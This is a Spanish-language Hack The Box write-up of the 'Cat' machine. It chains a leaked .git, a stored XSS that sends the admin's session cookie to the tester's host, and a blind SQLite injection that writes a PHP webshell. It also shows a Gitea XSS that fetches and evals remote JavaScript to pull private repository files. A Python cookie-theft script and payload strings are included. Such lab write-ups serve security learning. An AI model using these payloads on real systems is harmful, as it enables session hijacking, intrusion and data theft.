@@ -1,0 +1,251 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cat - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Cat, a medium Hack The Box machine: a leaked .git, stored XSS for session theft, a blind SQLite injection, and a Gitea XSS-to-CSRF chain to root.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Cat</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-04-26">abril 26, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>28 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Source Review</span>
+                <span class="writeup-tag">XSS</span>
+                <span class="writeup-tag">Session Hijacking</span>
+                <span class="writeup-tag">SQL Injection</span>
+                <span class="writeup-tag">SQLite</span>
+                <span class="writeup-tag">Gitea</span>
+                <span class="writeup-tag">CSRF</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/cat/cat.png" alt="Cat" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>Cat expone SSH y una única web:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-04-26 23:23 EDT" width="1023" height="475" loading="lazy" decoding="async"></figure>
+<p>El sitio es "Best Cat Competition" en <code>cat.htb</code>, con una galería de gatos ganadores:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/02.png" alt="http://10.10.11.53/ 301 Moved Permanently Apache2.4.41, CountryRESERVEDZZ, HTTPSer" width="1884" height="232" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/03.png" alt="-8 Import bookmarks... JParrot 0S5  Hack The Box 3 OSINT Services JVuln DB J Privacy" width="1426" height="471" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/04.png" alt="Congratulations, Misti!" width="478" height="54" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/05.png" alt="Congratulations, Nixie!" width="431" height="45" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/06.png" alt="Congratulations, JohnCuack!" width="483" height="58" loading="lazy" decoding="async"></figure>
+<p>El registro está abierto, y la sección de ganadores ya nos da posibles usuarios:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/07.png" alt="‘ test@test.com ‘" width="687" height="363" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/08.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1041" height="286" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/09.png" alt="Output File: /home/lordvortex/Academia/maquinas/maquina/content/reports/http_cat.htb/__25-" width="1141" height="686" loading="lazy" decoding="async"></figure>
+
+<h2 id="git">Un .git expuesto y su código</h2>
+<p>El sitio trae un directorio <code>.git</code> expuesto. GitHack reconstruye el árbol de trabajo a partir de él, lo que nos entrega todo el código PHP:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/10.png" alt="» python3 GitHack.py http://cat.htb/.git/" width="450" height="66" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/11.png" alt="B css =img_winners e accept cat.php ®config.php e delete_cat.php ® join.php" width="1262" height="128" loading="lazy" decoding="async"></figure>
+<p>Leer el código es donde empieza de verdad la máquina. <code>accept_cat.php</code> comprueba que la sesión sea de <code>axel</code> y luego mete <code>catName</code> directamente en la consulta:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/12.png" alt="if (isset($_SESSION&#x27;username&#x27;) &amp;&amp; $_SESSION&#x27;username&#x27; === &#x27;axel&#x27;)" width="892" height="230" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/13.png" alt="$sql_insert = INSERT INTO accepted_cats (name) VALUES (&#x27;$cat_name&#x27;);" width="901" height="150" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/14.png" alt="if (confirm(Are you sure you want to accept this cat?))" width="952" height="300" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/15.png" alt="if ($_SERVERREQUEST METHOD == GET &amp;&amp; isset($_GET&#x27;registerForm&#x27;))" width="1363" height="604" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/16.png" alt="$files = glob($reportsDir . &#x27;*.php&#x27;);" width="471" height="234" loading="lazy" decoding="async"></figure>
+<p>También confirmamos que el login da un mensaje distinguible para usuarios inexistentes:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/17.png" alt="curl -s &#x27;http://cat.htb/join.php?loginUsername=test&amp;loginPassword=test&amp;loginForm=hello&#x27;" width="1347" height="129" loading="lazy" decoding="async"></figure>
+<p>Así que probamos fuerza bruta contra axel. Hydra y ffuf corren, pero no sale nada:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/18.png" alt="» hydra -1 axel -P /usr/share/wordlists/rockyou.txt cat.htb http-get-form /join.php:login" width="1888" height="223" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/19.png" alt="fuff -w /usr/share/SecLists/Passwords/xato-net-10-million-passwords-1000000.txt -u &#x27;http" width="1867" height="92" loading="lazy" decoding="async"></figure>
+
+<h2 id="xss">XSS almacenado a través del username</h2>
+<p><code>contest.php</code> valida los campos del gato y bloquea comillas y ángulos ahí. El username, en cambio, no pasa por la misma validación:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/20.png" alt="if (contains_forbidden_content($cat_name, $forbidden_patterns)" width="726" height="298" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/21.png" alt="ing src=?php echo $cat&#x27;photo_path&#x27;; ? alt=?php echo $cat&#x27;cat_nan" width="817" height="241" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/22.png" alt="img src=111 onerror=fetch(*http://10.10.14.17/hola’) /" width="738" height="396" loading="lazy" decoding="async"></figure>
+<p>El truco es que cuando se envía un gato, el admin lo revisa, y esa página de revisión imprime el username de quien lo envió. Si el username es un payload XSS, se dispara en el navegador del admin:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/23.png" alt="Contest - Best Cat Community" width="775" height="597" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/24.png" alt="10.10.11.53 - - 01/May/2025 18:05:26 code 404, message File not found" width="802" height="193" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/25.png" alt="PHPSESSID Sst2sevmploTsOecm5qi6okk09 cathto / Session 35 faise faise" width="1229" height="145" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/26.png" alt="stvar i=new Image(); i.src=http://10.10.14.17/2 + document.cookie/script" width="779" height="385" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/27.png" alt="aasasdassdsasda" width="698" height="518" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/28.png" alt="10.10.11.53 - - 01/May/2025 18:18:47 “GET /?PHPSESSID=dvdtkvg67vgcphefl3ds8mmhks HTTP/1." width="1089" height="204" loading="lazy" decoding="async"></figure>
+<p>Registramos un usuario cuyo nombre es un script que envía <code>document.cookie</code> a nuestra máquina, subimos un gato con él y esperamos. La cookie de sesión no es HttpOnly, así que llega:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/29.png" alt="-8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services (3Vuln DB J Privacy" width="791" height="382" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/30.png" alt="10.10.11.53 - - 01/May/2025 22:56:16 GET /?PHPSESSID=emr3edpnbmnjj97099pkdténts HTTP/1." width="1035" height="564" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/31.png" alt="if (isset($_SESSION&#x27;username&#x27;) &amp;&amp; $_SESSION&#x27;username&#x27; === &#x27;axel&#x27;)" width="942" height="190" loading="lazy" decoding="async"></figure>
+<p>Con la cookie del admin somos admin. Como la máquina se reinicia de vez en cuando, lo fiable es automatizar todo el flujo: registrar un usuario XSS, loguearse, enviar un gato con un PNG falso en memoria y recargar hasta que caiga una cookie.</p>
+<pre data-language="python"><code>import requests, random, string, io
+
+def texto_aleatorio(longitud=7):
+    caracteres = string.ascii_letters + string.digits
+    return ''.join(random.choice(caracteres) for _ in range(longitud))
+
+user = texto_aleatorio()
+email = texto_aleatorio()
+
+url_register = f"http://cat.htb/join.php?username=&lt;script&gt;var+i%3Dnew+Image%28%29%3B+i.src%3D%22http%3A%2F%2F10.10.14.17%2F%3F%22+%2B+document.cookie&lt;%2Fscript&gt;&amp;email={email}%40asdasda.com&amp;password=hola&amp;registerForm=Register"
+url_login = 'http://cat.htb/join.php?loginUsername=&lt;script&gt;...&lt;/script&gt;&amp;loginPassword=hola&amp;loginForm=Login'
+
+requests.get(url_register)
+r = requests.get(url_login, allow_redirects=False)
+cookie = r.cookies.get('PHPSESSID')
+
+contenido_binario = b'\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR\x00\x00\x00o\x00\x00\x00J\x08\x06\x00\x00\x00\xb5\xa4\n\xe5'
+
+requests.post(
+    'http://cat.htb/contest.php',
+    data={'cat_name': user, 'age': '12', 'birthdate': '2122-12-23', 'weight': '12'},
+    files={'cat_photo': ('hehe.png', io.BytesIO(contenido_binario), 'image/png')},
+    cookies={'PHPSESSID': cookie},
+)</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/32.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=hey&#x27; -H &#x27;Cookie:" width="1344" height="218" loading="lazy" decoding="async"></figure>
+
+<h2 id="sqli">Inyección SQL ciega en accept_cat</h2>
+<p>Ahora que somos axel (sesión de admin), podemos tocar <code>accept_cat.php</code>. Su <code>cat_name</code> no está saneado, así que una comilla lo rompe: el mensaje de "gato añadido" deja de salir:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/33.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;)-- - -H &#x27;Co" width="1409" height="170" loading="lazy" decoding="async"></figure>
+<p>Es SQLite y la consulta es un <code>INSERT</code>, así que la lógica <code>AND/OR</code> no ayuda. Lo que sí funciona es un payload temporal. SQLite no tiene <code>sleep()</code>, pero <code>randomblob()</code> puede reservar un giga y congelar el backend unos segundos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/34.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;) union selec" width="1566" height="169" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/35.png" alt="curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); SELECT CAS" width="1892" height="196" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/36.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); SELECT CAS" width="1882" height="167" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/37.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); SELECT CAS" width="1883" height="199" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/38.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); SELECT CAS" width="1909" height="165" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/39.png" alt="» curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); SELECT CAS" width="1890" height="153" loading="lazy" decoding="async"></figure>
+<p>El payload cierra el insert con <code>')</code> y usa <code>CASE WHEN</code> alrededor de un blob enorme. Si la condición es cierta, la petición se cuelga; si no, vuelve al instante. Es un oráculo limpio, suficiente para enumerar tablas, longitudes y caracteres uno a uno.</p>
+<p>Mejor aún: con SQLite podemos hacer <code>ATTACH DATABASE</code> a un archivo dentro del webroot y escribir una webshell PHP en él.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/40.png" alt="curl -X POST &#x27;http://cat.htb/accept_cat.php&#x27; -d catId=123456&amp;catName=heyw&#x27;); ATTACH DAT" width="1919" height="211" loading="lazy" decoding="async"></figure>
+<p>Funciona:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/41.png" alt="-3 Import bookmarks... JParrot 05 JHack The Box JOSINT Services JVuln DB JPrivacy and" width="833" height="201" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/42.png" alt="-8 Import bookmarks... JParrot 0S JHack The Box J OSINT Services JVuln DB JPrivacy an" width="738" height="832" loading="lazy" decoding="async"></figure>
+<p>Desde ahí conseguimos reverse shell como <code>www-data</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/43.png" alt="bash: cannot set terminal process group (975): Inappropriate ioctl for device" width="840" height="257" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/44.png" alt="accepted_cats cats users" width="400" height="85" loading="lazy" decoding="async"></figure>
+
+<h2 id="rosa">De www-data a rosa</h2>
+<p>Sacamos la base SQLite de la app desde <code>/databases/cat.db</code> y crackeamos los hashes. Uno es de rosa:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/45.png" alt="2rosa rosamendoza485@gmatil.comac369922d560f17d6eeb8b2c7dec498c" width="1449" height="359" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/46.png" alt="d1bbba3670feb9435c9841e46e60ee2f" width="1314" height="450" loading="lazy" decoding="async"></figure>
+<p>Cambiamos de usuario y confirmamos la shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/47.png" alt="www-data@cat:/var/www/cat.htb$ su rosa" width="420" height="161" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/48.png" alt="uid=1001(rosa) gid=1001(rosa) groups=1001(rosa),4(adm)" width="582" height="112" loading="lazy" decoding="async"></figure>
+<p>rosa está en el grupo <code>adm</code>, lo que da acceso de lectura a los logs, muy útil en esta máquina:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/49.png" alt="rosa@cat:/home$ find / -perm -4000 2/dev/null" width="540" height="494" loading="lazy" decoding="async"></figure>
+<p>La enumeración de SUID muestra los habituales más <code>sensible-mda</code>, ligado a la entrega de correo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/50.png" alt="sensible-mda2776: sensible-mda - Required parameters elided." width="864" height="636" loading="lazy" decoding="async"></figure>
+
+<h2 id="mail">Correo, Gitea y un camino lento</h2>
+<p>Revisamos sockets y encontramos SMTP y Gitea en localhost:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/51.png" alt="May" width="1078" height="391" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/52.png" alt="rosa@cat:/var/log/audit$ ss -tuln" width="1279" height="326" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/53.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1632" height="995" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/54.png" alt="Powered by Gitea Version: 1.22.0 F" width="274" height="73" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/55.png" alt="-rwxr-sr-x 1 root smmsp 849K Mar 7 2020 /usr/lib/sm.bin/sendmail --- Sendmail_8.10.1/Send" width="1606" height="62" loading="lazy" decoding="async"></figure>
+<p>Los logs y backups mencionan <code>sendmail.cf</code> y entradas de auditoría alrededor del correo como <code>smmsp</code>, más tareas de cron:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/56.png" alt="/tmp/rust_mozprofile0241AJ/bookmarkbackups/bookmarks-2025-05-02_15_trOvsFRGcIDPThbaQV78hJ9" width="1252" height="70" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/57.png" alt="/var/log/journal/57e7eb2a83edde11a0f3602ef7e94d62/user-1001@2ec881a50ad045ee84ba6b0d5a7e05" width="1398" height="151" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/58.png" alt="1 root smmsp 64161 Aug 30 2024 sendmail.cf.bak" width="648" height="111" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/59.png" alt="root root 2743 Mar 14 2023 /etc/apt/sources.list.curtin.old" width="823" height="121" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/60.png" alt="type=SYSCALL msg=audit(1746221525.030:17884): arch=c000003e syscall=257 success=yes exit=5" width="1890" height="140" loading="lazy" decoding="async"></figure>
+<p>SMTP está abierto en localhost y el servidor está configurado como open relay:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/61.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-05-02 18:05 EDT" width="1892" height="434" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/62.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-05-02 18:23 EDT" width="759" height="330" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/63.png" alt="rosa@cat:/tmp/rust_mozprofile0241A/sessionstore-backups$ cat recovery.jsonlz4" width="824" height="184" loading="lazy" decoding="async"></figure>
+<p>Gitea también corre localmente, y entramos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/64.png" alt="-8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services JVuln DB (3 Privacy a" width="818" height="347" loading="lazy" decoding="async"></figure>
+<p>axel tiene un crontab que comprime su home, y procmail, sin mantenimiento desde hace años, está instalado. El buzón nos dice qué pasa:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/65.png" alt="indicating with different fields when the task will be run" width="785" height="617" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/66.png" alt="Submit questions/answers to the procmail-related mailinglist by sending to:" width="831" height="322" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/67.png" alt="by cat.htb (8.15.2/8.15.2/Debian-18) with ESMTP id 4854pnXk001592" width="1876" height="441" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/68.png" alt="by cat.htb (8.15.2/8.15.2/Debian-18) with ESMTP id 48S55SRY002268" width="1887" height="361" loading="lazy" decoding="async"></figure>
+
+<h2 id="gitea">Convertir un redirect de Gitea en XSS</h2>
+<p>Uno de los correos nos pide enviar el enlace de nuestro repositorio de Gitea a <code>jobert</code>. Esa versión de Gitea es vulnerable en la descripción del repositorio, así que el plan es que jobert abra nuestro enlace y ejecute JavaScript como él.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/69.png" alt="-8 Import bookmarks... JParrot 0S5  Hack The Box 3 OSINT Services JVuln DB J Privacy" width="1439" height="625" loading="lazy" decoding="async"></figure>
+<p>Creamos un repositorio y metemos el payload en la descripción:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/70.png" alt="a href=javascript:alert()Xss test/a" width="344" height="104" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/71.png" alt="Code () Issues" width="216" height="172" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/72.png" alt="=&#x27;http://10.10.14.2/hola.js&#x27;; XSS test/a" width="769" height="141" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/73.png" alt="a href=http://10.10.14.2/hola&#x27;XSS test/a" width="431" height="112" loading="lazy" decoding="async"></figure>
+<p>El primer payload no se dispara. Lo que tenemos al principio es un open redirect, no XSS, pero un URI <code>javascript:</code> dentro de un ancla se puede convertir en XSS:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/74.png" alt="10.10.14.2 - - 04/May/2025 20:16:50 code 404, message File not found" width="871" height="184" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/75.png" alt="8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services JVuln DB (3" width="645" height="328" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/76.png" alt="=javascript:eval(atob(*))" width="249" height="42" loading="lazy" decoding="async"></figure>
+<p>Construimos el script que queremos ejecutar en el cliente, lo pasamos a base64 y lo cargamos con <code>eval(atob(...))</code>:</p>
+<pre data-language="html"><code>&lt;a href=javascript:eval(atob("ZmV0Y2goImh0dHA6Ly8xMC4xMC4xNC4yL2hvbGEuanMiKS50aGVuKHI9PnIudGV4dCgpLnRoZW4oZXZhbCkp"))&gt;XSS test&lt;/a&gt;</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/77.png" alt="echo -n &#x27;fetch(http://10.10.14.2/hola.js).then(r=r.text().then(eval))&#x27;  base64 -w 0;" width="977" height="51" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/78.png" alt="href=javascript:eval(atob(*ZmVO0Y2golmhOdHA6LY" width="401" height="75" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/79.png" alt="10.10.14.2 - - 04/May/2025 20:25:49 code 404, message File not found" width="734" height="99" loading="lazy" decoding="async"></figure>
+<p>Le hacemos llegar el enlace a jobert por SMTP desde la propia máquina, porque el puerto 25 solo acepta conexiones locales:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/80.png" alt="axel@cat:~$ telnet localhost 25" width="340" height="45" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/81.png" alt="220 cat.htb ESMTP Sendmail 8.15.2/8.15.2/Debian-18; Mon, 5 May 2025 02:00:58 GMT;" width="850" height="436" loading="lazy" decoding="async"></figure>
+<p>Se dispara y recibimos callbacks:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/82.png" alt="10.10.11.53 - - 04/May/2025 22:03:50 code 404, message File not found" width="756" height="147" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/83.png" alt="var url = &#x27;http://localhost:3000/adninistrator/Employee-management/raw/branch/main/README." width="1010" height="277" loading="lazy" decoding="async"></figure>
+
+<h2 id="csrf">De XSS a CSRF</h2>
+<p>Gitea activa HttpOnly, así que robar la cookie de jobert queda descartado. En su lugar usamos su sesión para leer lo que axel no puede: un repositorio llamado <em>Employee-management</em> bajo <code>administrator</code>. Nuestro JavaScript lee los archivos raw y nos los envía:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/84.png" alt="» echo -n ‘fetch(http://localhost:3000/adninistrator/Employee-management/raw/branch/main/" width="1894" height="180" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/85.png" alt="10.10.11.53 - - 05/May/2025 16:49:07 GET /?IyBFbXBsb311ZSBNYW5hZ2VtZW50CINpdGUgdW5kZXIg" width="1888" height="190" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/86.png" alt="echo &#x27;IyBFbXBsb311ZSBNYW5hZ2VtZW50CINpdGUgdWSkZXIgY29uc3RydWNOaWIuL iBBdXRob3IpemVk IHVZ" width="1792" height="162" loading="lazy" decoding="async"></figure>
+<p>Pedir la raíz del repo falla, pero los documentos individuales sí funcionan, un detalle curioso: los listados están protegidos y los archivos raw no.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/87.png" alt="ZmV0Y2goImh0dHAGLY9sb2NhbGhvc3Q6MzAWMCOhZG1pbmlzdHIhdGIyLOVtcGxveWV1LW1hbmFnZW11bnQvIikgLn" width="1880" height="132" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/88.png" alt="ZmV0Y2goImh0dHABLY9sb2NhbGhvc3Q6MzAWMCOhZG1pbmlzdHIhdGIyLOVtcGxveWV1LW1hbmFnZW11bnQvemF3L2" width="1876" height="142" loading="lazy" decoding="async"></figure>
+<p>Pedimos <code>index.php</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/89.png" alt="10.10.11.53 - - 05/May/2025 17:08:30 GET /?Tm9@IGZvdWSkLgo= HTTP/1.1 200 -" width="856" height="226" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/90.png" alt="ZmVE);ZgoImh0dHA6Ly9sb2Mhthvc306MzAmC9hZGlpbmldeJ hdG9yLOVEcGxveWV1LW1hbmFnZW11bnQvemF3L2J" width="1876" height="142" loading="lazy" decoding="async"></figure>
+<p>Dentro hay credenciales, y no son las de Gitea:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/91.png" alt="UEhQX@FVVEhfUFcnXSkgfHwgC1AgICAKXINFULZFUlsnUEhQXOFVVEhTVVNFU1ddICE9ICR2YWxpZF91c2VybmFtZS" width="1893" height="161" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/92.png" alt=") cat index.php" width="1089" height="517" loading="lazy" decoding="async"></figure>
+<p>Son las de root. Hacemos <code>su</code> y terminamos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cat/93.png" alt="axel@cat: /homes su root" width="303" height="88" loading="lazy" decoding="async"></figure>
+
+        </div>
+  </article>
+</body>
+</html>
